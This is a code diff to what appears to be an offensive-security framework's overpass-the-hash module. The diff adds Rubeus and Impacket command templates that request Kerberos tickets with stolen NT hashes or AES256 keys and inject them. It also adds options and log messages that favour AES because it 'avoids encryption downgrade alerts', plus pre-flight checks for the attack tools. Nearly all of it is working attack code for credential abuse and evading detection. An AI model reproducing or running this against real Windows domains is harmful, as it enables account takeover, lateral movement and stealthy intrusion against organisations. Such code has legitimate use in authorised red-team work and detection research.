@@ -58,6 +58,7 @@ from winxploit.core.module_result import (
     CheckResult,
     ModuleResult,
 )
+from winxploit.utils.locale import sanitize_command_arg
 
 # ---------------------------------------------------------------------------
 # Constants
@@ -83,6 +84,19 @@ _IMPACKET_GETTGT = (
 _RUBEUS_ASKTGT = (
     'Rubeus.exe asktgt /user:{username} /domain:{domain} '
     '/rc4:{nt_hash} /dc:{dc_ip} /ptt'
+)
+
+# Rubeus asktgt with AES256 key (preferred over RC4)
+_RUBEUS_ASKTGT_AES = (
+    'Rubeus.exe asktgt /user:{username} /domain:{domain} '
+    '/aes256:{aes_key} /dc:{dc_ip} /ptt'
+)
+
+# Impacket getTGT with AES key
+_IMPACKET_GETTGT_AES = (
+    'python3 -m impacket.getTGT '
+    '-aesKey {aes_key} '
+    '{domain}/{username} -dc-ip {dc_ip}'
 )
 
 # Mimikatz overpass-the-hash
@@ -194,7 +208,28 @@ class OverpassTheHashModule(BaseModule):
                 "(NT hash is used as RC4 Kerberos key)"
             ),
             option_type=OptionType.STRING,
-            required=True,
+            required=False,
+            default="",
+        )
+        self.register_option(
+            name="AES_KEY",
+            description=(
+                "AES256 key for Kerberos authentication "
+                "(preferred over RC4 — avoids encryption downgrade alerts)"
+            ),
+            option_type=OptionType.STRING,
+            required=False,
+            default="",
+        )
+        self.register_option(
+            name="CCACHE_FILE",
+            description=(
+                "Output path for the ccache ticket file "
+                "(default: /tmp/<username>.ccache)"
+            ),
+            option_type=OptionType.STRING,
+            required=False,
+            default="",
         )
         self.register_option(
             name="DOMAIN",
@@ -237,12 +272,19 @@ class OverpassTheHashModule(BaseModule):
         3. Test transport port connectivity to the target host.
         """
         rhost = self.get_option("RHOST")
-        ntlm_hash = self.get_option("NTLM_HASH")
+        ntlm_hash = self.get_option("NTLM_HASH") or ""
+        aes_key = self.get_option("AES_KEY") or ""
         target_host = self.get_option("TARGET_HOST")
         transport = self.get_option("TRANSPORT")
 
-        # Validate hash
-        if not self._parse_hash(ntlm_hash):
+        # Validate: need either NTLM hash or AES key
+        if not ntlm_hash and not aes_key:
+            return CheckResult.not_vulnerable(
+                details="Either NTLM_HASH or AES_KEY must be provided"
+            )
+
+        # Validate hash format if provided
+        if ntlm_hash and not self._parse_hash(ntlm_hash):
             return CheckResult.not_vulnerable(
                 details=f"Invalid NTLM hash format: {ntlm_hash}"
             )
@@ -312,24 +354,49 @@ class OverpassTheHashModule(BaseModule):
 
         rhost = self.get_option("RHOST")
         username = self.get_option("USERNAME")
-        ntlm_hash = self.get_option("NTLM_HASH")
+        ntlm_hash = self.get_option("NTLM_HASH") or ""
+        aes_key = self.get_option("AES_KEY") or ""
         domain = self.get_option("DOMAIN")
         target_host = self.get_option("TARGET_HOST")
         command = self.get_option("COMMAND")
         transport = self.get_option("TRANSPORT")
+        ccache_opt = self.get_option("CCACHE_FILE") or ""
 
-        if not self._parse_hash(ntlm_hash):
+        if not ntlm_hash and not aes_key:
+            return ModuleResult.failure(
+                error="Either NTLM_HASH or AES_KEY must be provided"
+            )
+
+        if ntlm_hash and not self._parse_hash(ntlm_hash):
             return ModuleResult.failure(
                 error=f"Invalid NTLM hash format: {ntlm_hash}"
             )
+
+        # Sanitize user-supplied inputs
+        try:
+            command = sanitize_command_arg(command)
+        except ValueError as exc:
+            return ModuleResult.failure(
+                error=f"Input sanitization failed: {exc}"
+            )
+
+        use_aes = bool(aes_key and len(aes_key) == 64)
 
         try:
             # -- Step 1: Display configuration ---------------------------------
             output_lines.append(f"[*] Domain Controller: {rhost}")
             output_lines.append(f"[*] Username: {domain}\\{username}")
-            output_lines.append(
-                f"[*] Hash: {self._lm_hash[:8]}...:{self._nt_hash[:8]}..."
-            )
+            if use_aes:
+                output_lines.append(
+                    f"[*] AES256 key: {aes_key[:8]}...{aes_key[-4:]}"
+                )
+                output_lines.append(
+                    "[*] Using AES256 (preferred -- avoids RC4 downgrade alert)"
+                )
+            elif ntlm_hash:
+                output_lines.append(
+                    f"[*] Hash: {self._lm_hash[:8]}...:{self._nt_hash[:8]}..."
+                )
             output_lines.append(f"[*] Target: {target_host}")
             output_lines.append(f"[*] Transport: {transport}")
             output_lines.append(f"[*] Command: {command}")
@@ -353,13 +420,21 @@ class OverpassTheHashModule(BaseModule):
             output_lines.append("")
 
             # -- Step 3: Request TGT -------------------------------------------
-            output_lines.append(
-                "[*] Requesting TGT using NT hash as RC4 key ..."
-            )
+            if use_aes:
+                output_lines.append(
+                    "[*] Requesting TGT using AES256 key ..."
+                )
+            else:
+                output_lines.append(
+                    "[*] Requesting TGT using NT hash as RC4 key ..."
+                )
 
             tgt_result = await self._request_tgt(
                 session, rhost, username, domain,
-                self._lm_hash, self._nt_hash,
+                self._lm_hash if ntlm_hash else "aad3b435b51404eeaad3b435b51404ee",
+                self._nt_hash if ntlm_hash else "",
+                aes_key=aes_key if use_aes else "",
+                ccache_path=ccache_opt,
             )
 
             if not tgt_result["success"]:
@@ -532,6 +607,20 @@ class OverpassTheHashModule(BaseModule):
 
         return True
 
+    async def _check_tool_available(
+        self, session: Any, tool_name: str
+    ) -> bool:
+        """Check if a command-line tool is available on the system."""
+        try:
+            cmd = (
+                f"which {tool_name} 2>/dev/null || "
+                f"which impacket-{tool_name} 2>/dev/null"
+            )
+            stdout, _, rc = await self._exec(session, cmd)
+            return rc == 0 and bool(stdout.strip())
+        except Exception:
+            return False
+
     async def _request_tgt(
         self,
         session: Any,
@@ -540,45 +629,83 @@ class OverpassTheHashModule(BaseModule):
         domain: str,
         lm_hash: str,
         nt_hash: str,
+        aes_key: str = "",
+        ccache_path: str = "",
     ) -> dict[str, Any]:
-        """Request a TGT from the KDC using the NT hash.
+        """Request a TGT from the KDC using the NT hash or AES key.
 
         Tries Rubeus (Windows) first, then Impacket getTGT.
+
+        Args:
+            aes_key: Optional AES256 key (preferred over RC4/NT hash).
+            ccache_path: Optional output path for ccache file.
 
         Returns:
             dict with ``success``, ``error``, ``ccache_file``.
         """
-        # Try Rubeus on Windows
+        # Determine ccache output path
+        ccache_file = ccache_path or f"/tmp/{username}.ccache"
+
+        # Try Rubeus on Windows (pre-flight check)
         try:
-            rubeus_cmd = _RUBEUS_ASKTGT.format(
-                username=username, domain=domain,
-                nt_hash=nt_hash, dc_ip=dc_ip,
+            rubeus_available = await self._exec(
+                session, "where Rubeus.exe 2>nul"
             )
+            if rubeus_available[2] == 0 and rubeus_available[0].strip():
+                if aes_key:
+                    rubeus_cmd = _RUBEUS_ASKTGT_AES.format(
+                        username=username, domain=domain,
+                        aes_key=aes_key, dc_ip=dc_ip,
+                    )
+                else:
+                    rubeus_cmd = _RUBEUS_ASKTGT.format(
+                        username=username, domain=domain,
+                        nt_hash=nt_hash, dc_ip=dc_ip,
+                    )
 
-            stdout, stderr, rc = await self._exec(session, rubeus_cmd)
+                stdout, stderr, rc = await self._exec(session, rubeus_cmd)
 
-            if rc == 0 and "[+]" in stdout:
-                return {
-                    "success": True,
-                    "error": "",
-                    "ccache_file": "",  # Rubeus injects directly with /ptt
-                }
+                if rc == 0 and "[+]" in stdout:
+                    return {
+                        "success": True,
+                        "error": "",
+                        "ccache_file": "",  # Rubeus injects directly with /ptt
+                    }
         except Exception:
             pass
 
-        # Try Impacket getTGT
+        # Try Impacket getTGT (pre-flight check)
+        impacket_available = await self._check_tool_available(
+            session, "getTGT.py"
+        )
+        if not impacket_available:
+            return {
+                "success": False,
+                "error": (
+                    "Neither Rubeus nor Impacket getTGT found. "
+                    "Install Impacket ('pip install impacket') or "
+                    "place Rubeus.exe in PATH."
+                ),
+                "ccache_file": "",
+            }
+
         try:
-            gettgt_cmd = _IMPACKET_GETTGT.format(
-                lm_hash=lm_hash, nt_hash=nt_hash,
-                domain=domain, username=username,
-                dc_ip=dc_ip,
-            )
+            if aes_key:
+                gettgt_cmd = _IMPACKET_GETTGT_AES.format(
+                    aes_key=aes_key,
+                    domain=domain, username=username,
+                    dc_ip=dc_ip,
+                )
+            else:
+                gettgt_cmd = _IMPACKET_GETTGT.format(
+                    lm_hash=lm_hash, nt_hash=nt_hash,
+                    domain=domain, username=username,
+                    dc_ip=dc_ip,
+                )
 
             stdout, stderr, rc = await self._exec(session, gettgt_cmd)
 
             if rc == 0:
-                # getTGT outputs ccache file as username.ccache
-                ccache_file = f"{username}.ccache"
                 return {
                     "success": True,
                     "error": "",
